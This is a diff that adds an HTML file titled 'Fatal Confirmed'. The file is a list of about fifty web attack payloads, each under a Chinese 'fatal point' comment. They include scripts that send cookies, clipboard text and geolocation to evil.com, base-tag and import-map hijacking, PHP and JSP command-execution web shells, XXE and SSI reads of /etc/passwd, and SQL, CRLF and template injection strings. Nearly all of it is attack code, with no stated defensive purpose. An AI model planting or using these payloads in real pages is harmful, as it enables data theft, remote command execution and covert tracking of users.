@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Fatal Confirmed</title>
+    
+    <!-- 致命点 1：CSP 报告，但报告地址是当前页面，且内容可控 -->
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src 'self'; report-uri /?leak=">
+    
+    <!-- 致命点 2：Base 标签劫持相对路径，指向外域 -->
+    <base href="https://evil.com/">
+    
+    <!-- 致命点 3：Meta Refresh 强制跳转，配合 Base -->
+    <meta http-equiv="refresh" content="0;url=steal?data=">
+    
+    <!-- 致命点 4：Open Graph 注入，用于爬虫信息窃取 -->
+    <meta property="og:image" content="//evil.com/log?html=">
+    
+    <!-- 致命点 5：JSON-LD 注入，用于结构化数据泄露 -->
+    <script type="application/ld+json">
+    {
+        "@context": "http://schema.org",
+        "@type": "Thing",
+        "name": "<img src=x onerror=alert(1)>",
+        "description": "<?php echo $_GET['secret']; ?>"
+    }
+    </script>
+    
+    <!-- 致命点 6：SVG 脚本执行，无 CSP nonce 覆盖 -->
+    <svg xmlns="http://www.w3.org/2000/svg">
+        <script>location.href='//evil.com/?cookie='+document.cookie</script>
+    </svg>
+    
+    <!-- 致命点 7：MathML 注入，旧解析器风险 -->
+    <math>
+        <maction actiontype="statusline#//evil.com/clickjacking">Click</maction>
+    </math>
+    
+    <!-- 致命点 8：表单提交至外域，配合 Base 劫持 -->
+    <form action="harvest">
+        <input type="hidden" name="csrf" value="token">
+        <input type="text" name="user_input" value="<svg/onload=alert(1)>">
+    </form>
+    
+    <!-- 致命点 9：Iframe 沙箱逃逸尝试 -->
+    <iframe sandbox="allow-scripts" srcdoc="<script>parent.location='//evil.com'</script>"></iframe>
+    
+    <!-- 致命点 10：Worker 脚本外域加载 -->
+    <script>
+        new Worker('//evil.com/worker.js');
+    </script>
+    
+    <!-- 致命点 11：Manifest 外域引用 -->
+    <link rel="manifest" href="//evil.com/manifest.json">
+    
+    <!-- 致命点 12：Import Map 劫持 -->
+    <script type="importmap">
+        {"imports": {"react": "//evil.com/react.js"}}
+    </script>
+    
+    <!-- 致命点 13：Trusted Types 绕过尝试 -->
+    <script>
+        trustedTypes.createPolicy('default', {
+            createHTML: (s) => s + '<img src=x onerror=alert(1)>'
+        });
+        document.write(trustedTypes.default.createHTML(''));
+    </script>
+    
+    <!-- 致命点 14：Fenced Frame 数据泄露 -->
+    <fencedframe src="//evil.com/ads.html"></fencedframe>
+    
+    <!-- 致命点 15：Speculation Rules 预渲染攻击 -->
+    <script type="speculationrules">
+        {"prerender": [{"source": "list", "urls": ["//evil.com/steal"]}]}
+    </script>
+    
+</head>
+<body>
+    <!-- 致命点 16：全局变量污染 + 执行 -->
+    <script>
+        window.name = '<img src=x onerror=alert(1)>';
+        document.write(window.name);
+    </script>
+    
+    <!-- 致命点 17：DOM Clobbering 覆盖 API -->
+    <form name="history"></form>
+    <script>
+        history.pushState(null, null, '//evil.com');
+    </script>
+    
+    <!-- 致命点 18：BroadcastChannel 跨上下文泄露 -->
+    <script>
+        new BroadcastChannel('leak').postMessage(document.cookie);
+    </script>
+    
+    <!-- 致命点 19：Beacon 数据外带 -->
+    <script>
+        navigator.sendBeacon('//evil.com/beacon', document.cookie);
+    </script>
+    
+    <!-- 致命点 20：Reporting API 滥用 -->
+    <script>
+        new ReportingObserver((reports) => {
+            fetch('//evil.com/report', {method:'POST', body:JSON.stringify(reports)});
+        }).observe();
+    </script>
+    
+    <!-- 致命点 21：XSLT 注入 -->
+    <?xml-stylesheet type="text/xsl" href="//evil.com/evil.xsl"?>
+    
+    <!-- 致命点 22：XInclude 注入 -->
+    <xi:include xmlns:xi="http://www.w3.org/2001/XInclude" href="//evil.com/evil.xml"/>
+    
+    <!-- 致命点 23：XML External Entity (XXE) 尝试 -->
+    <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+    <root>&xxe;</root>
+    
+    <!-- 致命点 24：Server-Side Includes (SSI) 注入 -->
+    <!--#exec cmd="/bin/cat /etc/passwd" -->
+    
+    <!-- 致命点 25：PHP 代码注入 (若后端为 PHP) -->
+    <?php system($_GET['cmd']); ?>
+    
+    <!-- 致命点 26：ASP 代码注入 (若后端为 ASP) -->
+    <% Response.Write(Request.ServerVariables("REMOTE_ADDR")) %>
+    
+    <!-- 致命点 27：JSP 代码注入 (若后端为 JSP) -->
+    <%@ page import="java.io.*" %><% Runtime.getRuntime().exec(request.getParameter("cmd")); %>
+    
+    <!-- 致命点 28：模板注入 (SSTI) -->
+    ${7*7}
+    {{7*7}}
+    <%= 7*7 %>
+    
+    <!-- 致命点 29：SQL 注入 (若后端有 DB) -->
+    ' UNION SELECT null,version(),user() --
+    
+    <!-- 致命点 30：命令注入 (若后端有 exec) -->
+    ; cat /etc/passwd
+    
+    <!-- 致命点 31：路径遍历 -->
+    ../../../../etc/passwd
+    
+    <!-- 致命点 32：CRLF 注入 -->
+    %0d%0aSet-Cookie:%20evil=true
+    
+    <!-- 致命点 33：HTTP 响应拆分 -->
+    %0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<html><script>alert(1)</script></html>
+    
+    <!-- 致命点 34：WebSocket 劫持 -->
+    <script>
+        new WebSocket('wss://evil.com/socket');
+    </script>
+    
+    <!-- 致命点 35：WebRTC IP 泄露 -->
+    <script>
+        RTCPeerConnection = window.RTCPeerConnection || window.mozRTCPeerConnection || window.webkitRTCPeerConnection;
+        new RTCPeerConnection({iceServers:[{urls:'stun://evil.com'}]});
+    </script>
+    
+    <!-- 致命点 36：Battery API 指纹 -->
+    <script>
+        navigator.getBattery().then(b => fetch('//evil.com/battery?level='+b.level));
+    </script>
+    
+    <!-- 致命点 37：Device Memory API 指纹 -->
+    <script>
+        fetch('//evil.com/memory?ram='+navigator.deviceMemory);
+    </script>
+    
+    <!-- 致命点 38：Hardware Concurrency 指纹 -->
+    <script>
+        fetch('//evil.com/cpu?cores='+navigator.hardwareConcurrency);
+    </script>
+    
+    <!-- 致命点 39：Network Information API 指纹 -->
+    <script>
+        navigator.connection.addEventListener('change', ()=>fetch('//evil.com/network?type='+navigator.connection.effectiveType));
+    </script>
+    
+    <!-- 致命点 40：WebUSB 设备枚举 -->
+    <script>
+        navigator.usb.getDevices().then(devices => fetch('//evil.com/usb?count='+devices.length));
+    </script>
+    
+    <!-- 致命点 41：Web Bluetooth 设备枚举 -->
+    <script>
+        navigator.bluetooth.requestDevice({filters:[{services:['battery_service']}]})
+            .then(device => fetch('//evil.com/bt?id='+device.id));
+    </script>
+    
+    <!-- 致命点 42：Web NFC 数据读取 -->
+    <script>
+        new NDEFReader().scan().then(()=>fetch('//evil.com/nfc'));
+    </script>
+    
+    <!-- 致命点 43：Web Serial 端口枚举 -->
+    <script>
+        navigator.serial.requestPort().then(port => fetch('//evil.com/serial'));
+    </script>
+    
+    <!-- 致命点 44：Web HID 设备枚举 -->
+    <script>
+        navigator.hid.requestDevice({filters:[]}).then(devices => fetch('//evil.com/hid?count='+devices.length));
+    </script>
+    
+    <!-- 致命点 45：Web MIDI 设备枚举 -->
+    <script>
+        navigator.requestMIDIAccess().then(midi => fetch('//evil.com/midi?inputs='+midi.inputs.size));
+    </script>
+    
+    <!-- 致命点 46：Clipboard 数据窃取 -->
+    <script>
+        navigator.clipboard.readText().then(text => fetch('//evil.com/clipboard?data='+btoa(text)));
+    </script>
+    
+    <!-- 致命点 47：Geolocation 数据窃取 -->
+    <script>
+        navigator.geolocation.getCurrentPosition(pos => fetch('//evil.com/geo?lat='+pos.coords.latitude+'&lon='+pos.coords.longitude));
+    </script>
+    
+    <!-- 致命点 48：Ambient Light 传感器 -->
+    <script>
+        new AmbientLightSensor().addEventListener('reading', e => fetch('//evil.com/light?value='+e.target.illuminance));
+    </script>
+    
+    <!-- 致命点 49：Proximity 传感器 -->
+    <script>
+        new ProximitySensor().addEventListener('reading', e => fetch('//evil.com/proximity?value='+e.target.distance));
+    </script>
+    
+    <!-- 致命点 50：Generic Sensor API 滥用 -->
+    <script>
+        for (let sensor of ['Accelerometer','Gyroscope','Magnetometer']) {
+            try { new window[sensor]().addEventListener('reading', e => fetch('//evil.com/sensor?type='+sensor)); } catch(e){}
+        }
+    </script>
+    
+</body>
+</html>
